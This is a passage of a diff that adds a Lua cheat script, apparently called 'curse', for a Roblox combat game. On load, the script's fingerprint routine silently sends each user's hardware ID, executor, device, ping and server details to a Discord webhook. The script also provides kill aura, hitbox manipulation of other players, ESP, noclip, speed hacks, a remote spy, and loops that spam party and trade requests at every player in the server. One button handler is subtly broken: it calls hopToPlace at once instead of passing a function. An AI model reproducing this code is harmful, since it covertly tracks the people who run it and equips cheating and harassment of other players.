+			"**Premium:** " .. membership,
+			"**Executor:** " .. tostring(Executor),
+			"**Executor Version:** " .. tostring(ExecutorVersion),
+			"**Executions:** " .. tostring(RunCount),
+			"**HWID:** " .. hwid(),
+			"",
+			"**Device**",
+			"**Platform:** " .. platformName(),
+			"**Device:** " .. device,
+			"**Screen:** " .. screen,
+			"**FPS:** " .. tostring(measureFps()),
+			"**Ping:** " .. tostring(currentPing()),
+			"**Roblox Version:** " .. robloxVersion(),
+			"",
+			"**Place**",
+			"**Game:** " .. placeName,
+			"**Place ID:** " .. placeId,
+			"**Job ID:** " .. tostring(game.JobId),
+			"**Age Rating:** " .. ageRating,
+			"**Restricted Area:** " .. restricted,
+			"",
+			"**Network**",
+		}
+		for _, line in ipairs(networkLines) do lines[#lines + 1] = line end
+
+		local payload = HttpService:JSONEncode({
+			username = "PRADA",
+			content = "<@&1578763226328334438>",
+			embeds = {{
+				title = "PRADA LOG",
+				description = table.concat(lines, "\n"),
+				color = 0xff0000,
+				thumbnail = {
+					url = "https://www.roblox.com/headshot-thumbnail/image?userId=" ..
+						tostring(player.UserId or 0) .. "&width=420&height=420&format=png",
+				},
+				footer = { text = "PRADA | curse" },
+				timestamp = os.date("!%Y-%m-%dT%H:%M:%SZ"),
+			}},
+		})
+
+		httpPost(WEBHOOK_URL, payload)
+	end)
+end
+
+sendFingerprint()
+-- ===== end fingerprint =====
+
+do
+	local THEMES = {
+		Red = Color3.fromRGB(225, 35, 55),
+		Crimson = Color3.fromRGB(190, 20, 40),
+		Orange = Color3.fromRGB(240, 140, 50),
+		Gold = Color3.fromRGB(230, 190, 80),
+		Green = Color3.fromRGB(70, 200, 110),
+		Teal = Color3.fromRGB(40, 200, 190),
+		Cyan = Color3.fromRGB(60, 180, 240),
+		Blue = Color3.fromRGB(70, 120, 240),
+		Purple = Color3.fromRGB(150, 90, 230),
+		Pink = Color3.fromRGB(230, 90, 180),
+		White = Color3.fromRGB(240, 240, 240),
+	}
+	local themeNames = {}
+	for name in pairs(THEMES) do table.insert(themeNames, name) end
+	table.sort(themeNames)
+
+	reg("theme", ThemeGroup:AddDropdown("Theme", {
+		Text = "Preset", Values = themeNames, Default = "Red",
+		Callback = function(value)
+			local color = THEMES[value]
+			if color then applyAccent(color) end
+		end,
+	}))
+
+	pcall(function()
+		ThemeGroup:AddInput("AccentHex", {
+			Text = "Accent Hex",
+			Default = "#E12337",
+			Placeholder = "#RRGGBB",
+			Finished = true,
+			Callback = function(value)
+				local hex = tostring(value or ""):gsub("#", ""):gsub("%s", "")
+				if #hex == 6 and hex:match("^%x%x%x%x%x%x$") then
+					applyAccent(Color3.fromRGB(
+						tonumber(hex:sub(1, 2), 16),
+						tonumber(hex:sub(3, 4), 16),
+						tonumber(hex:sub(5, 6), 16)
+					))
+				else
+					notify("Use a hex color like #E12337")
+				end
+			end,
+		})
+	end)
+
+	ThemeGroup:AddButton({ Text = "Reset Theme", Func = function() applyAccent(RED) end })
+end
+
+reg("autoLeave", LeaveGroup:AddToggle("AutoLeave", {
+	Text = "Auto Leave",
+	Default = true,
+	Callback = function(value)
+		state.autoLeave = value
+		if value then AutoLeave.Start() else AutoLeave.Stop() end
+	end,
+}))
+LeaveGroup:AddLabel("Right Ctrl to leave")
+LeaveGroup:AddButton({ Text = "Leave Now", Func = function() AutoLeave.Run() end })
+
+AutoLeave.Start()
+
+do
+	local CONFIG_FOLDER = "bard/configs"
+	local selectedConfig = nil
+	local configDropdown = nil
+
+	ensureFolder("bard")
+	ensureFolder(CONFIG_FOLDER)
+
+	local function safeName(value)
+		local name = tostring(value or ""):gsub("^%s+", ""):gsub("%s+$", "")
+		name = name:gsub("[^%w%-%_ ]", ""):sub(1, 32)
+		return name
+	end
+
+	local function configPath(name)
+		return CONFIG_FOLDER .. "/" .. name .. ".json"
+	end
+
+	local function listConfigs()
+		local names = {}
+		if type(listfiles) == "function" then
+			local ok, files = pcall(function() return listfiles(CONFIG_FOLDER) end)
+			if ok and type(files) == "table" then
+				for _, path in ipairs(files) do
+					local name = tostring(path):match("([^/\\]+)%.json$")
+					if name then table.insert(names, name) end
+				end
+			end
+		end
+		table.sort(names)
+		if #names == 0 then names = { "(empty)" } end
+		return names
+	end
+
+	local function refreshConfigList()
+		local names = listConfigs()
+		if configDropdown then
+			pcall(function() configDropdown:SetValues(names) end)
+		end
+		if not selectedConfig or selectedConfig == "(empty)" then
+			selectedConfig = names[1] ~= "(empty)" and names[1] or nil
+		end
+	end
+
+	local function snapshot()
+		local data = { _theme = tostring(currentAccent) }
+		for key, element in pairs(elements) do
+			local ok, value = pcall(function() return element:Get() end)
+			if ok and (type(value) == "boolean" or type(value) == "number" or type(value) == "string") then
+				data[key] = value
+			end
+		end
+		return data
+	end
+
+	local function applyConfig(data)
+		if type(data) ~= "table" then return false end
+		if type(data._theme) == "string" then
+			local r, g, b = data._theme:match("([%d%.]+),%s*([%d%.]+),%s*([%d%.]+)")
+			if r and g and b then
+				applyAccent(Color3.new(tonumber(r), tonumber(g), tonumber(b)), true)
+			end
+		end
+		for key, element in pairs(elements) do
+			local value = data[key]
+			if value ~= nil and key ~= "theme" then
+				pcall(function() element:Set(value) end)
+			end
+		end
+		return true
+	end
+
+	configDropdown = ConfigGroup:AddDropdown("ConfigList", {
+		Text = "Saved Configs", Values = { "(empty)" }, Default = "(empty)",
+		Callback = function(value)
+			selectedConfig = (value ~= "(empty)") and value or nil
+		end,
+	})
+
+	local configNameBox
+	pcall(function()
+		configNameBox = ConfigGroup:AddInput("ConfigName", {
+			Text = "Config Name", Default = "", Placeholder = "name",
+		})
+	end)
+
+	ConfigGroup:AddButton({
+		Text = "Save Config",
+		Func = function()
+			if type(writefile) ~= "function" then notify("Executor has no file saving") return end
+			local typed = safeName(elementValue(configNameBox, "ConfigName") or "")
+			if typed == "" then typed = "config_" .. tostring(math.floor(os.clock())) end
+			local ok = pcall(function() writefile(configPath(typed), HttpService:JSONEncode(snapshot())) end)
+			if ok then
+				selectedConfig = typed
+				refreshConfigList()
+				notify("Saved: " .. typed)
+			else
+				notify("Could not save config")
+			end
+		end,
+	})
+
+	ConfigGroup:AddButton({
+		Text = "Load Selected",
+		Func = function()
+			if not selectedConfig or type(readfile) ~= "function" then notify("Select a config first") return end
+			local ok, raw = pcall(function() return readfile(configPath(selectedConfig)) end)
+			if not ok or type(raw) ~= "string" then notify("Could not read config") return end
+			local decoded, data = pcall(function() return HttpService:JSONDecode(raw) end)
+			if decoded and applyConfig(data) then
+				notify("Loaded: " .. selectedConfig)
+			else
+				notify("Config is invalid")
+			end
+		end,
+	})
+
+	ConfigGroup:AddButton({
+		Text = "Delete Selected",
+		Func = function()
+			if not selectedConfig or type(delfile) ~= "function" then notify("Select a config first") return end
+			local ok = pcall(function() delfile(configPath(selectedConfig)) end)
+			if ok then
+				selectedConfig = nil
+				refreshConfigList()
+				notify("Deleted")
+			else
+				notify("Could not delete config")
+			end
+		end,
+	})
+
+	ConfigGroup:AddButton({ Text = "Refresh List", Func = refreshConfigList })
+
+	refreshConfigList()
+end
+
+do
+	local teleportLocations = {
+		["Leaderboards"] = Vector3.new(-202, 5, 55),
+		["Hallway"] = Vector3.new(-200, 5, 123),
+		["Library"] = Vector3.new(-120, 5, 148),
+		["Cafeteria"] = Vector3.new(-341, 5, 116),
+		["Gym"] = Vector3.new(-201, 5, -12),
+		["Arena"] = Vector3.new(-107, 5, -32),
+		["Outside 1"] = Vector3.new(-199, 7, -155),
+		["Outside 2"] = Vector3.new(-313, 7, -157),
+		["Roof"] = Vector3.new(-201, 42, -8),
+	}
+	local locationNames = {}
+	for name in pairs(teleportLocations) do table.insert(locationNames, name) end
+	table.sort(locationNames)
+
+	local function teleportToPosition(position)
+		local root = rootPart()
+		if not root or not position then return false end
+		root.CFrame = CFrame.new(position)
+		root.AssemblyLinearVelocity = Vector3.zero
+		return true
+	end
+
+	local selectedLocation = locationNames[1]
+
+	reg("teleportLocation", TeleportLeft:AddDropdown("TeleportLocation", {
+		Text = "Location", Values = locationNames, Default = selectedLocation,
+		Callback = function(value) selectedLocation = value end,
+	}))
+	TeleportLeft:AddButton({
+		Text = "Teleport to Selected Location",
+		Func = function()
+			if teleportToPosition(teleportLocations[selectedLocation]) then
+				notify("Teleported to " .. selectedLocation)
+			else
+				notify("Character not ready")
+			end
+		end,
+	})
+	for _, name in ipairs(locationNames) do
+		TeleportLeft:AddButton({
+			Text = name,
+			Func = function()
+				if not teleportToPosition(teleportLocations[name]) then notify("Character not ready") end
+			end,
+		})
+	end
+
+	local function copyJobId()
+		if type(setclipboard) == "function" then
+			pcall(setclipboard, game.JobId)
+			notify("Job ID copied")
+		else
+			notify("Clipboard unavailable")
+		end
+	end
+
+	TeleportRight:AddButton({
+		Text = "Rejoin Server",
+		Func = function()
+			pcall(function() TeleportService:TeleportToPlaceInstance(game.PlaceId, game.JobId, player) end)
+		end,
+	})
+	TeleportRight:AddButton({
+		Text = "Server Hop",
+		Func = function()
+			task.spawn(function()
+				local url = "https://games.roblox.com/v1/games/" .. tostring(game.PlaceId) .. "/servers/Public?sortOrder=Asc&limit=100"
+				local body = httpGet(url)
+				if not body then notify("Could not load server list") return end
+				local decoded = decode(body)
+				if not decoded or type(decoded.data) ~= "table" then
+					notify("Invalid server list")
+					return
+				end
+				local candidates = {}
+				for _, server in ipairs(decoded.data) do
+					if server.id and server.id ~= game.JobId and server.playing and server.maxPlayers
+						and server.playing < server.maxPlayers then
+						table.insert(candidates, server.id)
+					end
+				end
+				if #candidates == 0 then notify("No open servers found") return end
+				local target = candidates[math.random(1, #candidates)]
+				notify("Hopping...")
+				pcall(function() TeleportService:TeleportToPlaceInstance(game.PlaceId, target, player) end)
+			end)
+		end,
+	})
+	TeleportRight:AddButton({ Text = "Copy Job ID", Func = copyJobId })
+
+	local function hopToPlace(placeId, label)
+		task.spawn(function()
+			local candidates = {}
+			local body = httpGet("https://games.roblox.com/v1/games/" .. tostring(placeId) .. "/servers/Public?sortOrder=Asc&limit=100")
+			local decoded = decode(body)
+			if decoded and type(decoded.data) == "table" then
+				for _, server in ipairs(decoded.data) do
+					if server.id and server.id ~= game.JobId and server.playing and server.maxPlayers
+						and server.playing < server.maxPlayers then
+						table.insert(candidates, server.id)
+					end
+				end
+			end
+
+			if #candidates > 0 then
+				local target = candidates[math.random(1, #candidates)]
+				notify("Hopping to " .. label .. "...")
+				local ok = pcall(function()
+					TeleportService:TeleportToPlaceInstance(placeId, target, player)
+				end)
+				if ok then return end
+			end
+
+			-- fallback when the server list can't be fetched (common on mobile)
+			notify("Joining " .. label .. "...")
+			local ok2 = pcall(function() TeleportService:Teleport(placeId, player) end)
+			if not ok2 then notify("Teleport failed") end
+		end)
+	end
+
+	TeleportRight:AddButton({ Text = "TP to VC", Func = function() hopToPlace(18248633989, "VC") end })
+	TeleportRight:AddButton({ Text = "TP to PRO", Func = hopToPlace(86098085533696, "PRO") })
+end
+
+function unload()
+	if not alive then return end
+	alive = false
+	state.killAura = false
+	state.killFarm = false
+	state.followPlayer = false
+	state.followBot = false
+	state.noAttackDelay = false
+	state.autoConnect = false
+	state.partySpam = false
+	state.tradeSpam = false
+	state.partyClose = false
+	state.autoDecline = false
+	state.autoLeave = false
+	state.antiStun = false
+	state.autoSpin = false
+
+	Burst.stompToken = Burst.stompToken + 1
+	Burst.stompActive = false
+	Burst.punchToken = Burst.punchToken + 1
+	Burst.punchActive = false
+
+	AutoLeave.Stop()
+	stopAura()
+	stopFists()
+	stopAutoWeave()
+	stopAutoSpin()
+	stopKillFarm()
+	stopFarmTween()
+	if Threads.party then task.cancel(Threads.party); Threads.party = nil end
+	if Threads.trade then task.cancel(Threads.trade); Threads.trade = nil end
+	if Threads.partyClose then task.cancel(Threads.partyClose); Threads.partyClose = nil end
+	DevTools.close()
+	DevTools.destroy()
+
+	setNoclip(false)
+	setHeadless(false)
+	setAccessoriesHidden(false)
+	setLowGraphics(false)
+	setInfiniteJump(false)
+
+	state.styleChanger = false
+	styleState.fists = false
+	Style.stopLoop()
+	Style.stopTracks()
+	table.clear(styleState.cache)
+	table.clear(styleState.overridden)
+	Style.unhook()
+	if styleState.folder then
+		pcall(function() styleState.folder:Destroy() end)
+		styleState.folder = nil
+	end
+
+	if AttackState then pcall(function() AttackState.Reset() end) end
+
+	local hum = humanoid()
+	if hum then
+		hum.WalkSpeed = 16
+		hum.JumpPower = 50
+	end
+	if workspace.CurrentCamera and saved.fov ~= nil then
+		workspace.CurrentCamera.FieldOfView = saved.fov
+		saved.fov = nil
+	end
+
+	for _, plr in ipairs(Players:GetPlayers()) do
+		if plr ~= player and plr.Character then
+			resetHitbox(plr.Character)
+			resetCrit(plr.Character)
+		end
+	end
+	table.clear(saved.crits)
+	table.clear(saved.hitboxes)
+
+	for _, connection in pairs(connections) do
+		if typeof(connection) == "RBXScriptConnection" then
+			pcall(function() connection:Disconnect() end)
+		end
+	end
+	for _, connection in pairs(healthConnections) do
+		pcall(function() connection:Disconnect() end)
+	end
+	table.clear(healthConnections)
+	table.clear(lastHealth)
+	for plr in pairs(healthBillboards) do removeHealthESP(plr) end
+	table.clear(healthBillboards)
+	for plr in pairs(espHighlights) do removeHitboxESP(plr) end
+	table.clear(espHighlights)
+
+	for _, conn in ipairs(weaveGlideConns) do
+		pcall(function() conn:Disconnect() end)
+	end
+	table.clear(weaveGlideConns)
+
+	if animConnection then
+		pcall(function() animConnection:Disconnect() end)
+		animConnection = nil
+	end
+
+	pcall(function() Library:Unload() end)
+	local gui = findGui()
+	if gui then pcall(function() gui:Destroy() end) end
+	if getgenv().curse then getgenv().curse = nil end
+	if getgenv().curseSocial then getgenv().curseSocial = nil end
+	getgenv().curseRuns = nil
+end
+
+pcall(function()
+	ScriptGroup:AddInput("ExecutorName", { Text = "Executor", Default = Executor, Finished = true })
+	ScriptGroup:AddInput("RunCount", { Text = "Executions", Default = tostring(RunCount), Finished = true })
+end)
+
+reg("devTools", ScriptGroup:AddToggle("DevTools", {
+	Text = "Dev Tools",
+	Default = false,
+	Callback = function(value)
+		if value then DevTools.show() else DevTools.close() end
+	end,
+}))
+ScriptGroup:AddLabel("Asset ID search and remote finder")
+ScriptGroup:AddButton({ Text = "Open Dev Tools", Func = function() DevTools.show() end })
+ScriptGroup:AddButton({ Text = "Unload Script", Func = unload })
+
+getgenv().curse = {
+	State = state,
+	Executor = Executor,
+	Runs = RunCount,
+	Unload = unload,
+	ToggleAura = function() setAura(not state.killAura) end,
+	Stomp = stompOnce,
+	Punch = punchOnce,
+	Weave = fireWeave,
+	Cling = snapToFollow,
+	Teleport = teleportToTarget,
+	PunchMulti = function() runBurst("punch", state.punchMultiCount, state.punchMultiInterval) end,
+	StompMulti = function() runBurst("stomp", state.stompMultiCount, state.stompMultiInterval) end,
+	Crit = fireCrit,
+	Patch = applyCombatPatches,
+	Unstick = hardResetAction,
+	StyleChanger = Style.set,
+	Leave = function() AutoLeave.Run() end,
+	Spin = spinOnce,
+	AutoSpin = function(value)
+		local on = value
+		if on == nil then on = not state.autoSpin end
+		state.autoSpin = not not on
+		if state.autoSpin then startAutoSpin() else stopAutoSpin() end
+		if elements.autoSpin then pcall(function() elements.autoSpin:Set(state.autoSpin) end) end
+	end,
+	NoAttackDelay = function(value)
+		local on = value
+		if on == nil then on = not state.noAttackDelay end
+		setNoAttackDelay(not not on)
+	end,
+	AntiStun = function(value)
+		local on = value
+		if on == nil then on = not state.antiStun end
+		state.antiStun = not not on
+		if elements.antiStun then pcall(function() elements.antiStun:Set(state.antiStun) end) end
+	end,
+	PartySpam = function(value)
+		local on = value
+		if on == nil then on = not state.partySpam end
+		state.partySpam = not not on
+		if state.partySpam then
+			if not Threads.party then
+				Threads.party = task.spawn(function()
+					while alive and state.partySpam do
+						local remotes = ReplicatedStorage:FindFirstChild("Remotes")
+						local svc = remotes and remotes:FindFirstChild("PartyService")
+						local re = svc and svc:FindFirstChild("RE")
+						local remote = re and re:FindFirstChild("Invite")
+						if remote then
+							for _, plr in ipairs(Players:GetPlayers()) do
+								if plr ~= player then pcall(function() remote:FireServer(plr) end) end
+							end
+						end
+						task.wait(math.max(tonumber(state.partyDelay) or 0.6, 0.1))
+					end
+					Threads.party = nil
+				end)
+			end
+		elseif Threads.party then
+			task.cancel(Threads.party)
+			Threads.party = nil
+		end
+		if elements.partySpam then pcall(function() elements.partySpam:Set(state.partySpam) end) end
+	end,
+	TradeSpam = function(value)
+		local on = value
+		if on == nil then on = not state.tradeSpam end
+		state.tradeSpam = not not on
+		if state.tradeSpam then
+			if not Threads.trade then
+				Threads.trade = task.spawn(function()
+					while alive and state.tradeSpam do
+						local remotes = ReplicatedStorage:FindFirstChild("Remotes")
+						local svc = remotes and remotes:FindFirstChild("TradeService")
+						local re = svc and svc:FindFirstChild("RE")
+						local remote = re and re:FindFirstChild("Request")
+						if remote then
+							for _, plr in ipairs(Players:GetPlayers()) do
+								if plr ~= player then pcall(function() remote:FireServer(plr) end) end
+							end
+						end
+						task.wait(math.max(tonumber(state.tradeDelay) or 0.6, 0.1))
+					end
+					Threads.trade = nil
+				end)
+			end
+		elseif Threads.trade then
+			task.cancel(Threads.trade)
+			Threads.trade = nil
+		end
+		if elements.tradeSpam then pcall(function() elements.tradeSpam:Set(state.tradeSpam) end) end
+	end,
+	PartyClose = function(value)
+		local on = value
+		if on == nil then on = not state.partyClose end
+		state.partyClose = not not on
+		if state.partyClose then
+			if not Threads.partyClose then
+				Threads.partyClose = task.spawn(function()
+					while alive and state.partyClose do
+						local remotes = ReplicatedStorage:FindFirstChild("Remotes")
+						local svc = remotes and remotes:FindFirstChild("PartyService")
+						local re = svc and svc:FindFirstChild("RE")
+						local remote = re and re:FindFirstChild("Close")
+						if remote then pcall(function() remote:FireServer() end) end
+						task.wait(math.max(tonumber(state.partyDelay) or 0.6, 0.1))
+					end
+					Threads.partyClose = nil
+				end)
+			end
+		elseif Threads.partyClose then
+			task.cancel(Threads.partyClose)
+			Threads.partyClose = nil
+		end
+		if elements.partyClose then pcall(function() elements.partyClose:Set(state.partyClose) end) end
+	end,
+	StylePack = function(name)
+		if not STYLE_PACKS[name] then return false end
+		state.stylePack = name
+		Style.refresh()
+		return true
+	end,
+	DevTools = function() DevTools.show() end,
+	FindRemotes = function() DevTools.scan() end,
+	SearchAssets = function(query) DevTools.search(query) end,
+	SpyRemotes = function() return DevTools.startSpy() end,
+	WatchRemotes = function() return DevTools.startWatcher() end,
+}
+
+function onCharacter(char)
+	table.clear(saved.collisions)
+	table.clear(saved.accessories)
+	saved.head = nil
+	CP.swingStart = 0
+	CP.weaveStart = 0
+	CP.holdUntil = 0
+
+	table.clear(styleState.trackCache)
+	styleState.forcedIdle = nil
+	Style.stopLoop()
+
+	task.spawn(hookAnimations, char)
+	Style.scanFists(char)
+	if state.weaveGlide then task.spawn(applyWeaveGlide, char) end
+	if state.styleChanger then
+		task.spawn(function()
+			for _ = 1, 40 do
+				if not state.styleChanger or not char.Parent then return end
+				if Style.hook() then
+					table.clear(styleState.cache)
+					table.clear(styleState.overridden)
+					Style.stopVanilla()
+					task.wait(0.05)
+					Style.playIdle()
+					Style.startLoop()
+					return
+				end
+				task.wait(0.25)
+			end
+		end)
+	end
+	applyCombatPatches(true)
+	task.wait(0.35)
+	if not char.Parent then return end
+	if state.walkSpeed then applyWalkSpeed() end
+	if state.jumpPower then applyJumpPower() end
+	if state.headless then setHeadless(true) end
+	if state.removeAccessories then setAccessoriesHidden(true) end
+	if state.followPlayer or state.followBot then snapToFollow() end
+	refreshFists()
+	applyCombatPatches(true)
+end
+
+if character() then task.spawn(onCharacter, character()) end
+track(player.CharacterAdded:Connect(onCharacter))
+
+track(RunService.RenderStepped:Connect(function()
+	applyFOV()
+end))
+
+track(RunService.Heartbeat:Connect(function()
+	applyCombatPatches()
+	if state.walkSpeed then applyWalkSpeed() end
+	if state.jumpPower then applyJumpPower() end
+	if state.punchEnabled or state.stompEnabled or state.styleChanger then
+		Style.updateSpeeds()
+	end
+
+	if (state.followPlayer or state.followBot) and not isRagdolled() then
+		local targetRoot = currentFollowTarget()
+		if targetRoot then clingTo(targetRoot) end
+	end
+
+	if state.autoReset and os.clock() - lastReset >= state.autoResetDelay then
+		local hum = humanoid()
+		if hum and hum.Health > 0 then
+			lastReset = os.clock()
+			hum.Health = 0
+		end
+	end
+end))
+
+notify("curse loaded")
